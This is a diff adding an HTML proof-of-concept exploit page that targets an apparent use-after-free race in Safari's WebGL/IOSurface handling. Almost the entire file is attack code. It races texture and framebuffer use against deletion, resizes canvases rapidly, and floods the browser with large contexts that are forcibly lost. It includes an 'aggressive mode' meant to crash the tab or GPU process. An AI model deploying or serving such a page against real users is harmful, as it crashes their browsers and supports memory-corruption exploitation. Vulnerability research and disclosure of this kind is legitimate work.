@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Safari IOSurface UAF PoC</title>
+    <style>
+        body {
+            background: #0a0a0a;
+            color: #00ff00;
+            font-family: 'Courier New', monospace;
+            padding: 40px;
+            font-size: 14px;
+        }
+        h1 { color: #ff3333; }
+        .warning {
+            background: #330000;
+            border: 2px solid #ff0000;
+            padding: 20px;
+            margin: 20px 0;
+        }
+        #log {
+            background: #111;
+            border: 1px solid #333;
+            padding: 15px;
+            height: 400px;
+            overflow-y: auto;
+            white-space: pre-wrap;
+        }
+        .error { color: #ff4444; }
+        .success { color: #44ff44; }
+        .info { color: #4444ff; }
+        button {
+            background: #ff0000;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            cursor: pointer;
+            margin: 10px;
+        }
+        button:hover { background: #cc0000; }
+        canvas { 
+            width: 1px; 
+            height: 1px; 
+            position: absolute;
+            left: -9999px;
+        }
+    </style>
+</head>
+<body>
+    <h1>⚠️ Safari WebGL IOSurface UAF PoC</h1>
+    
+    <div class="warning">
+        <strong>VULNERABILITY DEMONSTRATION</strong><br><br>
+        This page exploits a race condition in IOSurface via WebGL.<br>
+        It will attempt to trigger a Use-After-Free in Safari's GPU process.<br><br>
+        <strong>Expected result:</strong> Safari tab crash or GPU process crash
+    </div>
+    
+    <button onclick="startExploit()">🚀 START EXPLOIT</button>
+    <button onclick="stopExploit()">⏹ STOP</button>
+    <button onclick="aggressiveMode()">💀 AGGRESSIVE MODE</button>
+    
+    <h3>Exploit Log:</h3>
+    <div id="log"></div>
+    
+    <div id="canvases"></div>
+
+<script>
+let running = false;
+let contexts = [];
+let frameCount = 0;
+let aggressive = false;
+
+function log(msg, type = '') {
+    const logDiv = document.getElementById('log');
+    const time = new Date().toISOString().substr(11, 12);
+    const className = type ? `class="${type}"` : '';
+    logDiv.innerHTML += `<span ${className}>[${time}] ${msg}</span>\n`;
+    logDiv.scrollTop = logDiv.scrollHeight;
+}
+
+function createContext(id) {
+    const canvas = document.createElement('canvas');
+    canvas.width = 256 + (id % 8) * 128;
+    canvas.height = 256 + (id % 8) * 128;
+    canvas.id = `c${id}`;
+    document.getElementById('canvases').appendChild(canvas);
+    
+    const gl = canvas.getContext('webgl2', {
+        antialias: false,
+        depth: true,
+        stencil: true,
+        preserveDrawingBuffer: false,
+        powerPreference: 'high-performance'
+    }) || canvas.getContext('webgl');
+    
+    if (gl) {
+        contexts.push({ canvas, gl, textures: [], framebuffers: [], renderbuffers: [] });
+    }
+    return gl;
+}
+
+function createResources(ctx) {
+    const gl = ctx.gl;
+    const sizes = [64, 128, 256, 512, 1024, 2048];
+    
+    // Create textures - each backed by IOSurface
+    for (let i = 0; i < 20; i++) {
+        const tex = gl.createTexture();
+        const size = sizes[Math.floor(Math.random() * sizes.length)];
+        
+        gl.bindTexture(gl.TEXTURE_2D, tex);
+        gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, size, size, 0, gl.RGBA, gl.UNSIGNED_BYTE, null);
+        gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MIN_FILTER, gl.LINEAR);
+        gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MAG_FILTER, gl.LINEAR);
+        
+        ctx.textures.push(tex);
+    }
+    
+    // Create framebuffers with texture attachments
+    for (let i = 0; i < 10; i++) {
+        const fb = gl.createFramebuffer();
+        const rb = gl.createRenderbuffer();
+        const tex = ctx.textures[i % ctx.textures.length];
+        
+        gl.bindFramebuffer(gl.FRAMEBUFFER, fb);
+        gl.framebufferTexture2D(gl.FRAMEBUFFER, gl.COLOR_ATTACHMENT0, gl.TEXTURE_2D, tex, 0);
+        
+        gl.bindRenderbuffer(gl.RENDERBUFFER, rb);
+        gl.renderbufferStorage(gl.RENDERBUFFER, gl.DEPTH_COMPONENT16, 256, 256);
+        gl.framebufferRenderbuffer(gl.FRAMEBUFFER, gl.DEPTH_ATTACHMENT, gl.RENDERBUFFER, rb);
+        
+        ctx.framebuffers.push(fb);
+        ctx.renderbuffers.push(rb);
+    }
+    
+    gl.bindFramebuffer(gl.FRAMEBUFFER, null);
+}
+
+function destroyResources(ctx) {
+    const gl = ctx.gl;
+    
+    // Delete in random order to maximize race potential
+    const shuffled = [...ctx.textures].sort(() => Math.random() - 0.5);
+    
+    for (const tex of shuffled) {
+        gl.deleteTexture(tex);
+    }
+    
+    for (const fb of ctx.framebuffers) {
+        gl.deleteFramebuffer(fb);
+    }
+    
+    for (const rb of ctx.renderbuffers) {
+        gl.deleteRenderbuffer(rb);
+    }
+    
+    ctx.textures = [];
+    ctx.framebuffers = [];
+    ctx.renderbuffers = [];
+}
+
+function raceOperation(ctx) {
+    const gl = ctx.gl;
+    
+    if (ctx.textures.length === 0) return;
+    
+    // Randomly access textures while they might be getting deleted
+    const tex = ctx.textures[Math.floor(Math.random() * ctx.textures.length)];
+    const fb = ctx.framebuffers[Math.floor(Math.random() * ctx.framebuffers.length)];
+    
+    try {
+        // Bind and use texture
+        gl.bindTexture(gl.TEXTURE_2D, tex);
+        
+        // Try to read from framebuffer
+        gl.bindFramebuffer(gl.FRAMEBUFFER, fb);
+        
+        if (gl.checkFramebufferStatus(gl.FRAMEBUFFER) === gl.FRAMEBUFFER_COMPLETE) {
+            // Read pixels - may access freed IOSurface backing
+            const pixels = new Uint8Array(256 * 256 * 4);
+            gl.readPixels(0, 0, 256, 256, gl.RGBA, gl.UNSIGNED_BYTE, pixels);
+            
+            // Upload to texture - may race with deletion
+            gl.texSubImage2D(gl.TEXTURE_2D, 0, 0, 0, 256, 256, gl.RGBA, gl.UNSIGNED_BYTE, pixels);
+        }
+        
+        // Draw something
+        gl.clearColor(Math.random(), Math.random(), Math.random(), 1);
+        gl.clear(gl.COLOR_BUFFER_BIT | gl.DEPTH_BUFFER_BIT);
+        
+    } catch (e) {
+        log(`GL Error: ${e.message}`, 'error');
+    }
+    
+    gl.bindFramebuffer(gl.FRAMEBUFFER, null);
+}
+
+async function exploitLoop() {
+    log('Starting exploit loop...', 'info');
+    
+    while (running) {
+        frameCount++;
+        
+        for (const ctx of contexts) {
+            // Create resources
+            createResources(ctx);
+            
+            // Race: access while potentially freeing
+            for (let i = 0; i < (aggressive ? 100 : 20); i++) {
+                raceOperation(ctx);
+            }
+            
+            // Destroy resources
+            destroyResources(ctx);
+        }
+        
+        // Rapid context resize - triggers IOSurface reallocation
+        if (frameCount % 10 === 0) {
+            for (const ctx of contexts) {
+                const newSize = 256 + Math.floor(Math.random() * 1024);
+                ctx.canvas.width = newSize;
+                ctx.canvas.height = newSize;
+            }
+        }
+        
+        // Force GPU sync
+        for (const ctx of contexts) {
+            ctx.gl.finish();
+        }
+        
+        if (frameCount % 100 === 0) {
+            log(`Frames: ${frameCount} | Contexts: ${contexts.length}`, 'info');
+        }
+        
+        // Aggressive mode: no yielding
+        if (!aggressive) {
+            await new Promise(r => setTimeout(r, 0));
+        }
+    }
+}
+
+async function loseContextAttack() {
+    log('Starting context loss attack...', 'error');
+    
+    while (running) {
+        // Create many contexts rapidly
+        for (let i = 0; i < 50; i++) {
+            const canvas = document.createElement('canvas');
+            canvas.width = 2048;
+            canvas.height = 2048;
+            const gl = canvas.getContext('webgl2');
+            if (gl) {
+                // Allocate large textures
+                const tex = gl.createTexture();
+                gl.bindTexture(gl.TEXTURE_2D, tex);
+                gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, 4096, 4096, 0, gl.RGBA, gl.UNSIGNED_BYTE, null);
+                
+                // Force allocation
+                gl.finish();
+                
+                // Immediately lose context
+                const ext = gl.getExtension('WEBGL_lose_context');
+                if (ext) {
+                    ext.loseContext();
+                }
+            }
+            document.getElementById('canvases').appendChild(canvas);
+        }
+        
+        // Clean up
+        document.getElementById('canvases').innerHTML = '';
+        contexts = [];
+        
+        log(`Context loss cycle complete`, 'info');
+        await new Promise(r => setTimeout(r, 100));
+    }
+}
+
+function startExploit() {
+    if (running) return;
+    running = true;
+    aggressive = false;
+    
+    log('='.repeat(50), 'info');
+    log('EXPLOIT STARTED', 'success');
+    log('Creating WebGL contexts...', 'info');
+    
+    // Create multiple WebGL contexts
+    for (let i = 0; i < 8; i++) {
+        if (createContext(i)) {
+            log(`Created WebGL context ${i}`, 'success');
+        }
+    }
+    
+    log(`Total contexts: ${contexts.length}`, 'info');
+    log('Starting race condition attack...', 'error');
+    
+    // Run both attacks in parallel
+    exploitLoop();
+    loseContextAttack();
+}
+
+function stopExploit() {
+    running = false;
+    log('Exploit stopped', 'info');
+    log(`Total frames: ${frameCount}`, 'info');
+}
+
+function aggressiveMode() {
+    if (!running) {
+        startExploit();
+    }
+    aggressive = true;
+    log('⚠️ AGGRESSIVE MODE ENABLED - High crash probability!', 'error');
+    log('Removing frame delays, maximum pressure on GPU...', 'error');
+}
+
+// Auto-start on load for demo
+window.onload = () => {
+    log('Safari IOSurface UAF Exploit loaded', 'info');
+    log('Click START EXPLOIT to begin', 'info');
+    log('', '');
+    log('This exploit triggers a race condition in IOSurface', 'info');
+    log('by rapidly creating/destroying WebGL resources.', 'info');
+    log('', '');
+    log('If Safari crashes, the vulnerability is confirmed.', 'error');
+};
+</script>
+
+</body>
+</html>
